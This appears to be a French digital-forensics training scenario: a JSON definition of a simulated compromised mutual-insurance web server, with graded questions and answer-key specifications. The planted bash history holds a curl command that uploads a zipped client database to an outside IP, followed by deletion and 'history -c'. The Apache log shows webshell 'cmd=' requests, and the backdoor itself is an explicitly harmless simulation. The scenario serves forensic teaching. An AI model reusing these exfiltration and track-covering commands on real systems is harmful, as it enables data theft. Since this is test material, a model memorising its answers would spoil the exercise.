@@ -1,0 +1,81 @@
+{
+  "id": "s3-serveur-web",
+  "titre": "Le serveur web compromis",
+  "niveau": 3,
+  "duree_conseillee_h": 6,
+  "blocs": ["C1", "C2", "C3", "C4", "C5", "C6"],
+  "dossier": {
+    "numero": "CASE-2026-103",
+    "intitule": "Intrusion et fuite de données, site de la Mutuelle Jàmm",
+    "scelle": "S-103",
+    "fuseau_source": "UTC"
+  },
+  "disque": {
+    "table": "mbr",
+    "taille_mio": 72,
+    "format_remis": "raw",
+    "partitions": [
+      {"debut": 2048, "secteurs": 131072, "systeme": "ext4", "etiquette": "srv-web"}
+    ]
+  },
+  "fichiers": [
+    {"chemin": "var/www/html/index.html", "sort": "conserve", "mtime": "2026-02-02T08:00:00Z",
+     "contenu": {"type": "texte", "texte": "<!doctype html>\n<html lang=\"fr\"><head><title>Mutuelle Jàmm</title></head>\n<body><h1>Bienvenue</h1><p>Espace adhérents</p></body></html>\n"}},
+    {"chemin": "var/www/html/contact.php", "sort": "conserve", "mtime": "2026-02-02T08:00:00Z",
+     "contenu": {"type": "texte", "texte": "<?php\n// Formulaire de contact\n$nom = htmlspecialchars($_POST['nom'] ?? '');\necho 'Merci ' . $nom;\n"}},
+    {"chemin": "var/www/html/uploads/logo.png", "sort": "conserve", "mtime": "2026-05-14T02:13:57Z",
+     "trompeur": true,
+     "contenu": {"type": "texte", "texte": "<?php\n// ARGUS DF, exercice de formation : porte dérobée SIMULÉE, elle n'exécute rien.\n// Une vraie porte dérobée passerait le paramètre « cmd » à l'interpréteur de commandes.\nif (isset($_GET['cmd'])) { echo 'simulation : ' . htmlspecialchars($_GET['cmd']); }\n"}},
+    {"chemin": "var/log/apache2/access.log", "sort": "conserve", "mtime": "2026-05-14T02:31:20Z",
+     "contenu": {"type": "journal_apache", "lignes_normales": 80, "debut": "2026-05-13T18:00:00Z",
+                 "attaque": [
+                   "203.0.113.45 - - [14/May/2026:02:13:41 +0000] \"POST /contact.php HTTP/1.1\" 200 512 \"-\" \"python-requests/2.32\"",
+                   "203.0.113.45 - - [14/May/2026:02:14:03 +0000] \"GET /uploads/logo.png?cmd=id HTTP/1.1\" 200 54 \"-\" \"python-requests/2.32\"",
+                   "203.0.113.45 - - [14/May/2026:02:20:15 +0000] \"GET /uploads/logo.png?cmd=ls%20/srv/data HTTP/1.1\" 200 211 \"-\" \"python-requests/2.32\""]}},
+    {"chemin": "home/deploy/.bash_history", "sort": "conserve", "mtime": "2026-05-14T02:31:05Z",
+     "contenu": {"type": "texte", "texte": "cd /var/www/html\ngit pull\nsudo systemctl reload apache2\nzip -r /tmp/.cache/sauvegarde_clients.zip /srv/data/clients\ncurl -T /tmp/.cache/sauvegarde_clients.zip http://203.0.113.45:8080/depot/\nrm /tmp/.cache/sauvegarde_clients.zip\nrm /var/www/html/uploads/capture_ecran.png\nhistory -c\n"}},
+    {"chemin": "tmp/.cache/sauvegarde_clients.zip", "sort": "supprime", "mtime": "2026-05-14T02:24:48Z",
+     "contenu": {"type": "zip", "fichiers": {
+       "clients/adherents.csv": {"type": "csv_clients", "lignes": 400},
+       "clients/cotisations_2026.csv": {"type": "csv_clients", "lignes": 300},
+       "clients/LISEZMOI.txt": {"type": "texte", "texte": "Export complet des adhérents, ne pas diffuser.\n"}}}},
+    {"chemin": "var/www/html/uploads/capture_ecran.png", "sort": "ecrase", "mtime": "2026-05-14T02:18:30Z",
+     "contenu": {"type": "png", "largeur": 96, "hauteur": 96}}
+  ],
+  "questions": [
+    {"id": "Q1", "bloc": "C1", "points": 2, "type": "sha256",
+     "intitule": "SHA-256 de l'image remise, vérifié avant toute analyse.",
+     "cle": {"nom": "image_sha256"}},
+    {"id": "Q2", "bloc": "C2", "points": 1, "type": "texte",
+     "intitule": "Système de fichiers de la partition.",
+     "cle": {"nom": "systeme", "partition": 0}},
+    {"id": "Q3", "bloc": "C2", "points": 2, "type": "correspondance", "valeur": "texte",
+     "intitule": "Fichiers présents dont l'extension ne correspond pas au contenu : chemin et type réel.",
+     "cle": {"nom": "extension_trompeuse"}},
+    {"id": "Q4", "bloc": "C4", "points": 2, "type": "texte",
+     "intitule": "Adresse IP qui a utilisé la porte dérobée, d'après le journal Apache.",
+     "cle": {"nom": "motif", "chemin": "var/log/apache2/access.log", "motif": "^(\\S+) .*cmd="}},
+    {"id": "Q5", "bloc": "C4", "points": 2, "type": "date", "tolerance_s": 1,
+     "intitule": "Date et heure de dernière modification de la porte dérobée, en UTC.",
+     "cle": {"nom": "mtime", "chemin": "var/www/html/uploads/logo.png"}},
+    {"id": "Q6", "bloc": "C4", "points": 2, "type": "texte",
+     "intitule": "Commande qui a envoyé les données hors du serveur, telle qu'elle a été tapée.",
+     "cle": {"nom": "ligne", "chemin": "home/deploy/.bash_history", "contient": "curl"}},
+    {"id": "Q7", "bloc": "C3", "points": 2, "type": "choix", "choix": ["intact", "partiel", "metadonnees_seules", "non_liste"],
+     "intitule": "État de tmp/.cache/sauvegarde_clients.zip d'après les métadonnées du système de fichiers.",
+     "cle": {"nom": "etat_supprime", "chemin": "tmp/.cache/sauvegarde_clients.zip"}},
+    {"id": "Q8", "bloc": "C3", "points": 3, "type": "sha256",
+     "intitule": "SHA-256 de l'archive sauvegarde_clients.zip retrouvée par carving.",
+     "cle": {"nom": "carving_sha256", "chemin": "tmp/.cache/sauvegarde_clients.zip"}},
+    {"id": "Q9", "bloc": "C3", "points": 2, "type": "ensemble",
+     "intitule": "Fichiers contenus dans cette archive.",
+     "cle": {"nom": "zip_noms", "chemin": "tmp/.cache/sauvegarde_clients.zip"}},
+    {"id": "Q10", "bloc": "C3", "points": 2, "type": "choix", "choix": ["oui", "non"], "eliminatoire_si": "oui",
+     "intitule": "La capture d'écran supprimée (uploads/capture_ecran.png) peut-elle être restituée intacte ?",
+     "cle": {"nom": "carving_intact", "chemin": "var/www/html/uploads/capture_ecran.png"}},
+    {"id": "Q11", "bloc": "C5", "points": 6, "type": "humain",
+     "intitule": "Rapport signé avec ARGUS DF : déroulé de l'intrusion, données exposées, limites. Noté sur la grille commune (grille-rapport.md)."},
+    {"id": "Q12", "bloc": "C6", "points": 3, "type": "humain",
+     "intitule": "Confirmez avec blkls et icat de The Sleuth Kit que l'archive retrouvée occupait des blocs libres, et expliquez pourquoi l'inode ne permet plus de la relire."}
+  ]
+}
